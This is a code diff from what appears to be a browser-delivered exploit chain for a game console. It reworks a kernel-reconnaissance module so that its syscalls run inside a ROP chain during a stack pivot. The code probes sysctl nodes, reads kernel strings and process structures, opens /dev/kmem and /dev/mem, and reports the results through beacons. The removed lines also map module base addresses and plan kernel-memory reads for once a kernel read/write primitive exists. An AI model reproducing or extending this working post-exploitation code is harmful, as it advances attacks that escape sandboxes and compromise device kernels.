@@ -1,28 +1,170 @@
-//#region Kernel Recon — syscall-surface experiment (read-only, fault-guarded)
-// Runs after the userland verdict is settled. Every probe is a syscall: a bad
-// pointer or missing node returns an errno instead of crashing WebContent, so
-// the experiment cannot fault the chain the way raw memory reads would.
-// Beacon tags: KRECON-* one line per finding, flushed after every phase.
-// Nothing in here writes anywhere: sysctl reads only, O_RDONLY opens that are
-// closed immediately, directory listings. The three kernel reads the Ziggy
-// Discord asked for stay ARMED — they need a kernel R/W primitive to run.
+//#region Kernel Recon — batched syscall-surface experiment (read-only)
+// Post-verdict native_call is unreliable (the pivot pass leaves the stage
+// machine spent: capture guards on a stale saved-return). So the recon rides
+// INSIDE the pivot pass instead: poc_run() is wrapped to append every recon
+// syscall to the batched ROP chain, which boot.js executes while the
+// machinery is healthy. Every result lands at RESULT_OFF + i*8 and all
+// buffers live in the stage heap; recon_report() then reads them back with
+// the plain stage DataView — zero native machinery after the verdict, so
+// the report can never fault the chain.
+//
+// Index contract: boot.js builds calls = [getpid] + poc_run() and stores each
+// call's rax at RESULT_OFF + i*8. KRECON_METAS[i] describes calls[i], so
+// METAS[0] = pid (boot's own getpid), METAS[1] = the notify request, and the
+// recon requests follow.
+//
+// Read-only discipline: sysctl size probes + reads, getuid/sandbox,
+// O_RDONLY opens that are never read from and left to the OS. A bad pointer
+// or missing node returns errno, never a crash.
+//
+// Beacon tags: KRECON-REPORT / KRECON-DONE, flushed per group.
 
-const KRECON_SUBNODES = 48; // KERN_PROC subnodes to map
-const KRECON_TOPLEVEL = 32; // sysctl top-level nodes to map
-const KRECON_KERNSUB = 64; // CTL_KERN second-level nodes to map
+const KRECON_TOPLEVEL = 32; // sysctl top-level nodes mapped
+const KRECON_KERNSUB = 32; // CTL_KERN second-level nodes mapped
+const KRECON_PROCSUB = 24; // KERN_PROC subnodes mapped against pid 0
 
-function krecon_errno(result) {
-  const signed = Number(BigInt.asIntN(64, to_bigint(result)));
-  return signed < 0 ? -signed : 0;
-}
+const KRECON_REQUESTS = [];
+const KRECON_METAS = [];
+const KRECON_ORIGINAL_POC_RUN = typeof poc_run === 'function' ? poc_run : null;
 
 function krecon_ename(errno) {
   const names = { 1: 'EPERM', 2: 'ENOENT', 9: 'EBADF', 12: 'ENOMEM', 13: 'EACCES', 14: 'EFAULT', 22: 'EINVAL', 34: 'ERANGE', 78: 'ENOSYS' };
   return names[errno] || 'e' + errno;
 }
 
-function krecon_hex(addr, length) {
-  const offset = stage_offset(to_number(addr), length);
+function krecon_mib(values) {
+  const mib = malloc(values.length * 4);
+  for (let i = 0; i < values.length; i++) write32(mib + i * 4, values[i]);
+  return mib;
+}
+
+function krecon_req(rax, args, meta) {
+  KRECON_REQUESTS.push({ rax: rax, address: native_context.targets.syscall_wrapper, args: args });
+  KRECON_METAS.push(meta);
+}
+
+// Existence/size probe: old=NULL with a real oldlenp slot the kernel fills.
+function krecon_probe(mib_values, name) {
+  const mib = krecon_mib(mib_values);
+  const size = malloc(8);
+  krecon_req(SYSCALL.sysctl, [mib, mib_values.length, 0, size, 0, 0], { kind: 'probe', name: name, size: size });
+}
+
+// Node read with a preallocated buffer wired to oldlenp at build time.
+function krecon_read(mib_values, buf_size, meta) {
+  const mib = krecon_mib(mib_values);
+  const buf = malloc(buf_size);
+  const size = malloc(8);
+  write64(size, buf_size);
+  krecon_req(SYSCALL.sysctl, [mib, mib_values.length, buf, size, 0, 0], {
+    kind: meta.kind,
+    name: meta.name,
+    buf: buf,
+    len: buf_size,
+  });
+}
+
+function krecon_string_arg(text) {
+  const bytes = new TextEncoder().encode(String(text));
+  const buf = malloc(bytes.length + 1);
+  const offset = buf - native_context.stage.backing;
+  for (let i = 0; i < bytes.length; i++) stage_view.setUint8(offset + i, bytes[i]);
+  stage_view.setUint8(offset + bytes.length, 0);
+  return { buf: buf, len: bytes.length };
+}
+
+//#region plan builder — runs at pivot-pass time inside healthy machinery
+function recon_plan() {
+  KRECON_REQUESTS.length = 0;
+  KRECON_METAS.length = 0;
+
+  // index 0 belongs to boot.js getpid — claim its slot for the report
+  KRECON_METAS.push({ kind: 'val', name: 'pid' });
+
+  // the original POC notification (unchanged behavior)
+  if (KRECON_ORIGINAL_POC_RUN) {
+    for (const request of KRECON_ORIGINAL_POC_RUN()) {
+      KRECON_REQUESTS.push(request);
+      KRECON_METAS.push({ kind: 'skip', name: 'notify' });
+    }
+  }
+
+  // identity
+  krecon_req(SYSCALL.getuid, [], { kind: 'val', name: 'uid' });
+  krecon_req(SYSCALL.is_in_sandbox, [], { kind: 'val', name: 'sandbox' });
+
+  // firmware via kern.sdk_version: translate then read, in one chain —
+  // the translate writes the 2-word MIB the read consumes right after.
+  const fw_name = krecon_string_arg('kern.sdk_version');
+  const fw_mib = malloc(8);
+  const fw_xlen = malloc(8);
+  write64(fw_xlen, 0x70);
+  krecon_req(SYSCALL.sysctl, [0x300000000, 2, fw_mib, fw_xlen, fw_name.buf, fw_name.len], { kind: 'skip', name: 'fw-translate' });
+  const fw_buf = malloc(8);
+  const fw_len = malloc(8);
+  write64(fw_len, 8);
+  krecon_req(SYSCALL.sysctl, [fw_mib, 2, fw_buf, fw_len, 0, 0], { kind: 'fw', name: 'fw', buf: fw_buf, len: 8 });
+
+  // kernel memory strings — the build string is FW-verification evidence
+  krecon_read([1, 1], 0x80, { kind: 'text', name: 'ostype' });
+  krecon_read([1, 2], 0x80, { kind: 'text', name: 'osrelease' });
+  krecon_read([1, 4], 0x200, { kind: 'text', name: 'version' });
+  krecon_read([1, 3], 8, { kind: 'u32', name: 'osrevision' });
+  krecon_read([1, 21], 16, { kind: 'hex', name: 'boottime' });
+
+  // top-level sysctl map
+  for (let node = 0; node < KRECON_TOPLEVEL; node++) krecon_probe([node], 'top' + node);
+
+  // CTL_KERN second-level map
+  for (let k = 1; k <= KRECON_KERNSUB; k++) krecon_probe([1, k], 'kern' + k);
+
+  // KERN_PROC subnode map against pid 0 (swapper exists every boot)
+  for (let x = 0; x < KRECON_PROCSUB; x++) krecon_probe([1, 14, x, 0], 'proc' + x);
+
+  // KERN_PROC_ALL: real kernel proc-structure read if retail allows it
+  krecon_read([1, 14, 0], 0x1000, { kind: 'hex', name: 'procall' });
+
+  // swapper kinfo_proc: raw struct layout reference
+  krecon_read([1, 14, 1, 0], 0x600, { kind: 'hex', name: 'kinfo0' });
+
+  // kernel-interesting device nodes: open only, never read, fd stays open
+  for (const dev of ['/dev/klog', '/dev/kmem', '/dev/mem']) {
+    const path = krecon_string_arg(dev);
+    krecon_req(SYSCALL.open, [path.buf, O_RDONLY, 0], { kind: 'val', name: 'open:' + dev });
+  }
+}
+//#endregion
+
+// Wrap poc_run: the recon syscalls execute inside the pivot chain. Called
+// exactly once per page load by boot.js at the pivot pass. Return order:
+// [notify, ...recon] — boot.js prepends getpid, so the final calls array is
+// [getpid, notify, ...recon] and KRECON_METAS[i] describes calls[i] 1:1.
+function poc_run() {
+  const base = KRECON_ORIGINAL_POC_RUN ? KRECON_ORIGINAL_POC_RUN() : [];
+  recon_plan(); // KRECON_REQUESTS/METAS = recon-only after the pid slot
+
+  // reassemble so calls[i] <-> METAS[i]: [pid] + [skip per base] + recon metas
+  const metas = [KRECON_METAS[0]];
+  const combined = [];
+  for (const request of base) {
+    combined.push(request);
+    metas.push({ kind: 'skip', name: 'notify' });
+  }
+  for (let i = 1; i < KRECON_METAS.length; i++) {
+    combined.push(KRECON_REQUESTS[i - 1]);
+    metas.push(KRECON_METAS[i]);
+  }
+
+  KRECON_REQUESTS.length = 0;
+  for (const request of combined) KRECON_REQUESTS.push(request);
+  KRECON_METAS.length = 0;
+  for (const meta of metas) KRECON_METAS.push(meta);
+  return combined;
+}
+
+//#region report — post-verdict, stage-DataView only, zero native machinery
+function krecon_stage_hex(buf, length) {
+  const offset = buf - native_context.stage.backing;
   let out = '';
   for (let i = 0; i < length; i++) {
     out += stage_view.getUint8(offset + i).toString(16).padStart(2, '0');
@@ -31,237 +173,94 @@ function krecon_hex(addr, length) {
   return out.trimEnd();
 }
 
-// Caller must run inside with_arena and consume buf before the next malloc.
-// Probe pass uses old=NULL (size discovery, always safe); read pass caps the
-// buffer at buf_size — an undersized buffer returns ENOMEM, never a crash.
-function krecon_sysctl(mib_values, buf_size) {
-  const mib = malloc(mib_values.length * 4);
-  for (let i = 0; i < mib_values.length; i++) write32(mib + i * 4, mib_values[i]);
-  const size = malloc(8);
-
-  const probe = native_syscall(SYSCALL.sysctl, [mib, mib_values.length, 0, size, 0, 0]);
-  const errno = krecon_errno(probe);
-  if (errno) return { ok: false, errno: errno, size: 0, buf: 0, length: 0 };
-
-  const total = Number(read64(size));
-  if (!buf_size) return { ok: true, errno: 0, size: total, buf: 0, length: 0 };
-
-  const length = Math.min(total || buf_size, buf_size);
-  const buf = malloc(length);
-  write64(size, length);
-  const result = native_syscall(SYSCALL.sysctl, [mib, mib_values.length, buf, size, 0, 0]);
-  const read_errno = krecon_errno(result);
-  if (read_errno) return { ok: false, errno: read_errno, size: total, buf: 0, length: 0 };
-  return { ok: true, errno: 0, size: total, buf: buf, length: Number(read64(size)) };
-}
-
-function krecon_map_node(prefix, mib_values) {
-  const probe = krecon_sysctl(mib_values, 0);
-  if (probe.ok) return prefix + ':' + probe.size;
-  if (probe.errno !== 2 && probe.errno !== 22 && probe.errno !== 78) return prefix + '!' + krecon_ename(probe.errno);
-  return null; // ENOENT/EINVAL/ENOSYS = node absent, not worth a line
-}
-
-//#region phases
-function krecon_phase_env() {
-  const pid = Number(native_syscall(SYSCALL.getpid, []));
-  const uid = Number(native_syscall(SYSCALL.getuid, []));
-  const sandboxed = Number(native_syscall(SYSCALL.is_in_sandbox, []));
-
-  let fw = 'unknown';
-  try { fw = get_fwversion() || 'unknown'; } catch (error) {}
-  let title = 'unknown';
-  try { title = get_title_id() || 'unknown'; } catch (error) {}
-
-  beacon('KRECON-ENV', `fw=${fw}|fwtag=${FW_VERSION}|pid=${pid}|uid=${uid}|sandbox=${sandboxed}|title=${title.slice(0, 32)}`);
-}
-
-function krecon_phase_modules() {
-  with_arena(() => {
-    const list_fn = dlsym(LIBKERNEL_HANDLE, 'sceKernelGetModuleListInternal');
-    const info_fn = dlsym(LIBKERNEL_HANDLE, 'sceKernelGetModuleInfo');
-
-    const handles = malloc(4 * 0x300);
-    const count = malloc(8);
-    const info = malloc(0x160);
-    const zero = new Uint8Array(0x160);
-
-    if (native_call(list_fn, [handles, 0x300, count]) !== 0n) {
-      beacon('KRECON-MODS', 'module list unavailable');
-      return;
-    }
-
-    const total = Math.min(Number(read64(count)), 0x300);
-    let line = '';
-    let seen = 0;
-    for (let i = 0; i < total; i++) {
-      const handle = read32(handles + i * 4);
-      write_buffer(info, zero);
-      write64(info, 0x160);
-      if (native_call(info_fn, [handle, info]) !== 0n) continue;
-
-      const name = read_string(info + 8).slice(0, 24);
-      const base = to_hex(read64(info + 0x108));
-      line += `${name}@${base} `;
-      if (++seen % 6 === 0) {
-        beacon('KRECON-MODS', line.trimEnd());
-        line = '';
-      }
-    }
-    if (line.trim()) beacon('KRECON-MODS', line.trimEnd());
-  });
-}
-
-function krecon_phase_sysctl_tree() {
-  with_arena(() => {
-    const top = [];
-    for (let node = 0; node < KRECON_TOPLEVEL; node++) {
-      const entry = krecon_map_node('' + node, [node]);
-      if (entry) top.push(entry);
-    }
-    beacon('KRECON-SC', top.join('|'));
-
-    const kern = [];
-    for (let k = 1; k <= KRECON_KERNSUB; k++) {
-      const entry = krecon_map_node('' + k, [1, k]);
-      if (entry) kern.push(entry);
-    }
-    beacon('KRECON-KERN', kern.join('|'));
-
-    // Strings straight out of kernel memory — the build string from
-    // kern.version is FW verification evidence with zero kernel R/W.
-    let strings = '';
-    const text_nodes = [[1, 1, 'ostype'], [1, 2, 'osrelease'], [1, 4, 'version']];
-    for (const [a, b, name] of text_nodes) {
-      try {
-        const read = krecon_sysctl([a, b], 0x200);
-        const value = read.ok ? read_string(read.buf).slice(0, 240) : 'errno=' + krecon_ename(read.errno);
-        strings += `${name}=${value} `;
-      } catch (error) {
-        strings += `${name}=EXC `;
-      }
-    }
-    try {
-      const revision = krecon_sysctl([1, 3], 8);
-      strings += 'osrevision=' + (revision.ok ? String(read32(revision.buf)) : 'errno=' + krecon_ename(revision.errno));
-    } catch (error) {
-      strings += 'osrevision=EXC';
-    }
-    beacon('KRECON-KSTR', strings.trimEnd());
-
-    // boottime: proves struct-valued nodes read back intact
-    try {
-      const boottime = krecon_sysctl([1, 21], 16);
-      const value = boottime.ok ? krecon_hex(boottime.buf, 16) : 'errno=' + krecon_ename(boottime.errno);
-      beacon('KRECON-KSTR', 'boottime=' + value);
-    } catch (error) {
-      beacon('KRECON-KSTR', 'boottime=EXC');
-    }
-  });
-}
-
-function krecon_phase_proc() {
-  with_arena(() => {
-    const pid = Number(native_syscall(SYSCALL.getpid, []));
-
-    // KERN_PROC subnode map against pid 0 (swapper exists on every boot)
-    const sub = [];
-    for (let x = 0; x < KRECON_SUBNODES; x++) {
-      const entry = krecon_map_node('' + x, [1, 14, x, 0]);
-      if (entry) sub.push(entry);
-    }
-    beacon('KRECON-PROC', sub.join('|'));
-
-    // KERN_PROC_ALL: a real kernel proc-structure read if retail allows it
-    const all = krecon_sysctl([1, 14, 0], 0x1000);
-    if (all.ok) {
-      beacon('KRECON-PROCALL', `size=${all.size}|entries~${Math.floor(all.size / 0x540)}|first64=${krecon_hex(all.buf, 64)}`);
-    } else {
-      beacon('KRECON-PROCALL', `errno=${all.errno} (${krecon_ename(all.errno)})`);
-    }
-
-    // our own kinfo_proc: raw layout reference for the struct-offset work
-    const self = krecon_sysctl([1, 14, 1, pid], 0x600);
-    if (self.ok) {
-      beacon('KRECON-KINFO', `size=${self.size}|first96=${krecon_hex(self.buf, 96)}`);
-    } else {
-      beacon('KRECON-KINFO', `errno=${self.errno} (${krecon_ename(self.errno)})`);
-    }
-  });
-}
-
-function krecon_phase_dev() {
-  with_arena(() => {
-    const path = alloc_string('/dev');
-    const fd = native_syscall(SYSCALL.open, [path, O_RDONLY]);
-    if (fd < 0n) {
-      beacon('KRECON-DEV', `opendir errno=${krecon_errno(fd)} (${krecon_ename(krecon_errno(fd))})`);
-      return;
-    }
-
-    const buf = malloc(0x800);
-    const count = native_syscall(SYSCALL.getdents, [fd, buf, 0x800]);
-    let names = '';
-    if (count > 0n) {
-      const offset = stage_offset(buf, 0x800);
-      let pos = 0;
-      let listed = 0;
-      const limit = Number(count);
-      while (pos + 10 <= limit && listed < 48) {
-        const reclen = stage_view.getUint16(offset + pos + 4, true);
-        if (!reclen) break;
-        const namlen = stage_view.getUint8(offset + pos + 9);
-        for (let j = 0; j < namlen; j++) names += String.fromCharCode(stage_view.getUint8(offset + pos + 10 + j));
-        names += ' ';
-        pos += reclen;
-        listed++;
-      }
-    }
-    native_syscall(SYSCALL.close, [fd]);
-    beacon('KRECON-DEV', `getdents=${Number(count)}|names=${names.trimEnd().slice(0, 480)}`);
-  });
-
-  // kernel-interesting device nodes: open then immediate close, no reads
-  let probes = '';
-  for (const dev of ['/dev/klog', '/dev/kmem', '/dev/console', '/dev/mem']) {
-    try {
-      const result = with_arena(() => {
-        const fd = native_syscall(SYSCALL.open, [alloc_string(dev), O_RDONLY]);
-        if (fd >= 0n) {
-          native_syscall(SYSCALL.close, [fd]);
-          return 'OPENED';
-        }
-        return krecon_ename(krecon_errno(fd));
-      });
-      probes += `${dev}=${result} `;
-    } catch (error) {
-      probes += `${dev}=EXC `;
-    }
+function krecon_stage_string(buf, limit) {
+  const offset = buf - native_context.stage.backing;
+  let out = '';
+  for (let i = 0; i < limit; i++) {
+    const byte = stage_view.getUint8(offset + i);
+    if (!byte) break;
+    out += String.fromCharCode(byte);
   }
-  beacon('KRECON-DEVPROBE', probes.trimEnd());
+  return out;
 }
-//#endregion
 
-async function kernel_recon() {
-  const phases = [krecon_phase_env, krecon_phase_modules, krecon_phase_sysctl_tree, krecon_phase_proc, krecon_phase_dev];
-  let completed = 0;
+function krecon_stage_u32(buf, plus) {
+  return stage_view.getUint32(buf - native_context.stage.backing + (plus || 0), true);
+}
 
-  for (const phase of phases) {
-    try {
-      phase();
-      completed++;
-    } catch (error) {
-      beacon('KRECON-FAIL', `${phase.name}: ${String((error && error.message) || error).slice(0, 120)}`);
-    }
+function krecon_result(index) {
+  const low = stage_view.getUint32(RESULT_OFF + index * 8, true);
+  const high = stage_view.getUint32(RESULT_OFF + index * 8 + 4, true);
+  if (low === CHAIN_SENTINEL_LO && high === CHAIN_SENTINEL_HI) return null;
+  return BigInt.asIntN(64, (BigInt(high) << 32n) | BigInt(low));
+}
+
+function recon_report() {
+  const group = [];
+  let pid = 'unknown';
+
+  const flush = () => {
+    if (!group.length) return;
+    beacon('KRECON-REPORT', group.join('|'));
     flush_beacons();
-    await nanosleep(20000000); // 20 ms between phases so beacons don't drop
-  }
+    group.length = 0;
+  };
 
-  // The three kernel reads the Ziggy Discord asked for. Fault-guarded in
-  // design, but they read kernel memory — blocked until a kernel R/W
-  // primitive exists (four-write verification first, then the primitive).
-  beacon('KRECON-ASKS', 'status=armed|primitive=none|reads=image-base:64B,DATA_BASE+0xDA3E0:0x100,ALLPROC+0x28D9EA0:8B');
-  beacon('KRECON-DONE', `phases=${completed}/${phases.length}|fw=${FW_VERSION}`);
+  for (let i = 0; i < KRECON_METAS.length; i++) {
+    const meta = KRECON_METAS[i];
+    const result = krecon_result(i);
+    if (meta.kind === 'skip') continue;
+
+    if (result === null) {
+      group.push(meta.name + '=NOTEXEC');
+      continue;
+    }
+    const signed = Number(result);
+    const err = signed < 0 ? 'errno=' + -signed + '(' + krecon_ename(-signed) + ')' : null;
+    const okval = '0x' + result.toString(16);
+
+    if (meta.kind === 'val') {
+      if (meta.name === 'pid') {
+        pid = String(signed);
+        group.push('pid=' + pid);
+      } else {
+        group.push(meta.name + '=' + (err || okval));
+      }
+      if (group.length >= 8) flush();
+    } else if (meta.kind === 'probe') {
+      if (signed < 0) group.push(meta.name + '=' + err);
+      else {
+        const size = Number(BigInt.asIntN(64, krecon_probe_size(meta.size)));
+        group.push(meta.name + '=ok' + (size ? ':sz' + size : ''));
+      }
+      if (group.length >= 10) flush();
+    } else if (meta.kind === 'text') {
+      group.push(meta.name + '=' + (err || krecon_stage_string(meta.buf, 240).slice(0, 240)));
+      if (meta.name === 'version') flush();
+      else if (group.length >= 4) flush();
+    } else if (meta.kind === 'u32') {
+      group.push(meta.name + '=' + (err || String(krecon_stage_u32(meta.buf, 0))));
+    } else if (meta.kind === 'fw') {
+      if (err) {
+        group.push('fw=' + err);
+      } else {
+        const raw = krecon_stage_u32(meta.buf, 0);
+        const bcd = (x) => (x >> 4) * 10 + (x & 0x0f);
+        group.push('fw=' + bcd((raw >> 24) & 0xff) + '.' + String(bcd((raw >> 16) & 0xff)).padStart(2, '0'));
+      }
+    } else if (meta.kind === 'hex') {
+      const length = Math.min(meta.len, meta.name === 'kinfo0' ? 96 : 64);
+      group.push(meta.name + '=' + (err || krecon_stage_hex(meta.buf, length)));
+      flush();
+    }
+  }
+  flush();
+  beacon('KRECON-DONE', 'requests=' + KRECON_METAS.length + '|pid=' + pid);
   flush_beacons();
+}
+
+function krecon_probe_size(slot) {
+  const offset = slot - native_context.stage.backing;
+  return BigInt(stage_view.getUint32(offset, true)) | (BigInt(stage_view.getUint32(offset + 4, true)) << 32n);
 }
 //#endregion
